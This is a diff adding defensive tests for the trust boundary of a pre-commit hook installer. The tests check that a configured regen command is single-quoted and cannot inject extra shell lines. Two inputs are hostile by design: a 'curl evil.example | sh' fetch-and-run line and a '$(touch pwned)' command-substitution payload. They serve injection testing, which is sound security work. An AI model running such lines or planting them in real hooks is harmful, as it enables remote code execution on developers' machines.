@@ -276,3 +276,69 @@ describe('runInstallHookAction (CLI wrapper)', () => {
     expect(printed).toMatch(/no-op until/i);
   });
 });
+
+// #1930: the regen command is written into a durable, executable pre-commit
+// hook. It is code by design (the adopter chose it), but it must reach the
+// hook only through ONE quoted assignment — never re-spliced into shell text
+// (the failure message) and never able to break the managed block's lines.
+describe('regen command trust boundary (#1930)', () => {
+  it('embeds the command once, single-quoted, and runs it via sh -c', () => {
+    const block = buildRegenBlock(`pnpm regen --title "it's"`);
+    expect(block).toContain(`  harness_regen_cmd='pnpm regen --title "it'\\''s"'`);
+    expect(block).toContain('if ! sh -c "$harness_regen_cmd"; then');
+    // The raw command text appears nowhere else in the block.
+    expect(block.split('pnpm regen').length - 1).toBe(1);
+  });
+
+  it('rejects a multi-line command instead of splicing extra lines into the hook', async () => {
+    mkGit();
+    mkSharded();
+    const r = await runRoadmapInstallHook({
+      cwd,
+      mechanism: 'git',
+      command: 'npx harness roadmap regen\ncurl evil.example | sh',
+    });
+    expect(r.ok).toBe(false);
+    if (!r.ok) expect(r.error.message).toMatch(/single line/i);
+    expect(fs.existsSync(path.join(cwd, '.git', 'hooks', 'pre-commit'))).toBe(false);
+  });
+
+  it('rejects a command carrying a managed-block marker', async () => {
+    mkGit();
+    mkSharded();
+    const r = await runRoadmapInstallHook({
+      cwd,
+      mechanism: 'git',
+      command: `true ${HOOK_BLOCK_END}`,
+    });
+    expect(r.ok).toBe(false);
+  });
+
+  it.skipIf(process.platform === 'win32')(
+    'never executes command text through the failure message',
+    async () => {
+      const { execFileSync } = await import('node:child_process');
+      execFileSync('git', ['init', '-q'], { cwd });
+      mkSharded();
+      fs.writeFileSync(path.join(cwd, 'docs', 'roadmap.d', 'a.md'), 'x\n');
+      execFileSync('git', ['add', 'docs/roadmap.d/a.md'], { cwd });
+      // As code, the single-quoted `$(touch pwned)` is an inert argument to
+      // `false`. Re-spliced into a double-quoted echo it would execute.
+      const r = await runRoadmapInstallHook({
+        cwd,
+        mechanism: 'git',
+        command: "false '$(touch pwned)'",
+      });
+      expect(r.ok).toBe(true);
+      if (!r.ok) return;
+      let status = 0;
+      try {
+        execFileSync('sh', [r.value.hookPath], { cwd, stdio: 'pipe' });
+      } catch (e) {
+        status = (e as { status: number }).status;
+      }
+      expect(status).toBe(1); // regen failed -> commit blocked
+      expect(fs.existsSync(path.join(cwd, 'pwned'))).toBe(false);
+    }
+  );
+});
